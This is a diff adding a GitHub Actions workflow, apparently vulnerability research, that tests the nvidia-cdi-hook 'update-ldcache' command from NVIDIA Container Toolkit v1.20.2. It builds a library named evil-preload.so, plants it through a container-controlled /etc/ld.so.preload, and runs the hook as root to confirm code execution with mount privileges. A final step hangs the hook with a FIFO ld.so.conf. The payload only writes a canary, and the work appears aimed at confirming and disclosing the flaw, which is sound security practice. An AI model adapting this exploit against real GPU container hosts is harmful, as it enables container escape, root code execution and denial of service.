@@ -1,0 +1,193 @@
+name: NCT v1.20.2 ldconfig authority-boundary research
+
+on:
+  push:
+    branches:
+      - research/gpt56sol-nct-v1202-ldconfig-20261214
+
+permissions:
+  contents: read
+
+jobs:
+  research:
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: Prepare tools
+        shell: bash
+        run: |
+          set -Eeuo pipefail
+          sudo apt-get update -qq
+          sudo apt-get install -y -qq file binutils gcc
+
+      - name: Download and verify released NVIDIA package
+        id: package
+        shell: bash
+        run: |
+          set -Eeuo pipefail
+          URL="https://github.com/NVIDIA/nvidia-container-toolkit/releases/download/v1.20.2/nvidia-container-toolkit_1.20.2_deb_amd64.tar.gz"
+          EXPECTED="8faf7f3abbd13606d7a8519cec00f49fba407e136328850453ac1f0f94a0652f"
+          curl --fail --silent --show-error --location "$URL" --output /tmp/nct-v1.20.2.tar.gz
+          printf '%s  %s\n' "$EXPECTED" /tmp/nct-v1.20.2.tar.gz | sha256sum --check --strict
+          rm -rf /tmp/nct-dist /tmp/nct-root
+          mkdir -p /tmp/nct-dist /tmp/nct-root
+          tar -xzf /tmp/nct-v1.20.2.tar.gz -C /tmp/nct-dist
+          while IFS= read -r -d '' deb; do
+            dpkg-deb --extract "$deb" /tmp/nct-root
+          done < <(find /tmp/nct-dist -type f -name '*.deb' -print0)
+          HOOK="$(find /tmp/nct-root -type f -name nvidia-cdi-hook -perm /111 -print -quit)"
+          test -n "$HOOK"
+          echo "HOOK=$HOOK" >> "$GITHUB_ENV"
+          echo "hook=$HOOK" >> "$GITHUB_OUTPUT"
+          echo '=== released hook identity ==='
+          sha256sum "$HOOK"
+          file "$HOOK"
+          "$HOOK" --version || true
+          go version -m "$HOOK" || true
+
+      - name: Probe default ldconfig linkage across common NVIDIA hosts
+        shell: bash
+        run: |
+          set -Eeuo pipefail
+          rm -rf /tmp/ldconfig-probes
+          mkdir -p /tmp/ldconfig-probes
+          images=(
+            ubuntu:24.04
+            debian:13
+            fedora:43
+            rockylinux:9
+            opensuse/leap:15.6
+            amazonlinux:2023
+            archlinux:latest
+          )
+          for image in "${images[@]}"; do
+            echo "=== IMAGE $image ==="
+            safe="$(printf '%s' "$image" | tr '/:' '__')"
+            if ! docker pull "$image"; then
+              echo "PULL_FAILED $image"
+              continue
+            fi
+            cid="$(docker create "$image")"
+            found=0
+            for p in /sbin/ldconfig /usr/sbin/ldconfig; do
+              out="/tmp/ldconfig-probes/${safe}-$(printf '%s' "$p" | tr '/' '_')"
+              if docker cp "$cid:$p" "$out" 2>/dev/null; then
+                found=1
+                echo "PATH=$p"
+                sha256sum "$out"
+                file "$out"
+                if readelf -l "$out" | grep -F 'Requesting program interpreter'; then
+                  echo "LINKAGE=DYNAMIC"
+                else
+                  echo "LINKAGE=NO_PT_INTERP"
+                fi
+              fi
+            done
+            docker rm -f "$cid" >/dev/null
+            if [[ "$found" -eq 0 ]]; then
+              echo "LDCONFIG_NOT_PRESENT"
+            fi
+          done
+
+      - name: Execute container-controlled preload through dynamic ldconfig primitive
+        shell: bash
+        run: |
+          set -Eeuo pipefail
+          ROOT=/mnt/nct-v1202-dynamic-root
+          sudo rm -rf "$ROOT"
+          sudo mkdir -p "$ROOT"/{etc,proc,sys,cap-mount}
+          sudo mount --bind "$ROOT" "$ROOT"
+          cleanup() {
+            sudo umount -l "$ROOT" 2>/dev/null || true
+          }
+          trap cleanup EXIT
+
+          cat >/tmp/dynamic-ldconfig.c <<'EOF'
+          int main(void) { return 0; }
+          EOF
+          gcc -O2 -o /tmp/dynamic-ldconfig /tmp/dynamic-ldconfig.c
+
+          interp="$(readelf -l /tmp/dynamic-ldconfig | sed -n 's/.*Requesting program interpreter: \(.*\)]/\1/p')"
+          test -n "$interp"
+          sudo install -D -m 0755 "$(readlink -f "$interp")" "$ROOT$interp"
+          while IFS= read -r dep; do
+            test -n "$dep" || continue
+            sudo install -D -m 0755 "$(readlink -f "$dep")" "$ROOT$dep"
+          done < <(ldd /tmp/dynamic-ldconfig | awk '/=> \/.*\(/ {print $3} /^\/.+ \(/ {print $1}')
+
+          cat >/tmp/preload.c <<'EOF'
+          #define _GNU_SOURCE
+          #include <errno.h>
+          #include <fcntl.h>
+          #include <stdio.h>
+          #include <sys/mount.h>
+          #include <sys/types.h>
+          #include <unistd.h>
+          __attribute__((constructor)) static void preload_constructor(void) {
+              errno = 0;
+              int mount_rc = mount("tmpfs", "/cap-mount", "tmpfs", 0, "size=64k");
+              int saved_errno = errno;
+              int fd = open("/preload-canary", O_WRONLY | O_CREAT | O_TRUNC, 0644);
+              if (fd >= 0) {
+                  dprintf(fd, "uid=%ld euid=%ld mount_rc=%d errno=%d\n",
+                          (long)getuid(), (long)geteuid(), mount_rc, saved_errno);
+                  close(fd);
+              }
+          }
+          EOF
+          gcc -shared -fPIC -O2 -o /tmp/evil-preload.so /tmp/preload.c
+          sudo install -m 0755 /tmp/evil-preload.so "$ROOT/evil-preload.so"
+          printf '%s\n' /evil-preload.so | sudo tee "$ROOT/etc/ld.so.preload" >/dev/null
+          printf '%s\n' '# controlled regular file' | sudo tee "$ROOT/etc/ld.so.conf" >/dev/null
+          cat >/tmp/state-dynamic.json <<EOF
+          {"ociVersion":"1.0.2","id":"nct-dynamic","status":"creating","pid":0,"bundle":"/tmp","root":"$ROOT"}
+          EOF
+
+          echo '=== dynamic primitive input ==='
+          file /tmp/dynamic-ldconfig
+          readelf -l /tmp/dynamic-ldconfig | grep -F 'Requesting program interpreter'
+          sudo "$HOOK" update-ldcache \
+            --ldconfig-path /tmp/dynamic-ldconfig \
+            --container-spec /tmp/state-dynamic.json
+
+          echo '=== dynamic primitive observed result ==='
+          sudo test -f "$ROOT/preload-canary"
+          sudo cat "$ROOT/preload-canary"
+          sudo test "$(sudo awk -F'[ =]' '{print $2}' "$ROOT/preload-canary")" = 0
+          sudo grep -q 'mount_rc=0' "$ROOT/preload-canary"
+          echo 'DYNAMIC_PRELOAD_EXECUTION_WITH_CAP_SYS_ADMIN=CONFIRMED'
+
+      - name: Test blocking ld.so.conf against released hook
+        shell: bash
+        run: |
+          set -Eeuo pipefail
+          ROOT=/mnt/nct-v1202-fifo-root
+          sudo rm -rf "$ROOT"
+          sudo mkdir -p "$ROOT"/{etc,proc,sys}
+          sudo mount --bind "$ROOT" "$ROOT"
+          cleanup() {
+            sudo umount -l "$ROOT" 2>/dev/null || true
+          }
+          trap cleanup EXIT
+          sudo mkfifo "$ROOT/etc/ld.so.conf"
+          cat >/tmp/state-fifo.json <<EOF
+          {"ociVersion":"1.0.2","id":"nct-fifo","status":"creating","pid":0,"bundle":"/tmp","root":"$ROOT"}
+          EOF
+
+          set +e
+          sudo timeout --kill-after=1s 5s "$HOOK" update-ldcache \
+            --ldconfig-path /sbin/ldconfig \
+            --container-spec /tmp/state-fifo.json \
+            >/tmp/fifo.stdout 2>/tmp/fifo.stderr
+          rc=$?
+          set -e
+          echo "FIFO_EXIT_CODE=$rc"
+          echo '=== stdout ==='
+          cat /tmp/fifo.stdout || true
+          echo '=== stderr ==='
+          cat /tmp/fifo.stderr || true
+          if [[ "$rc" -ne 124 && "$rc" -ne 137 ]]; then
+            echo 'Released hook did not block as hypothesized' >&2
+            exit 1
+          fi
+          echo 'FIFO_BLOCKING_OF_RELEASED_HOOK=CONFIRMED'
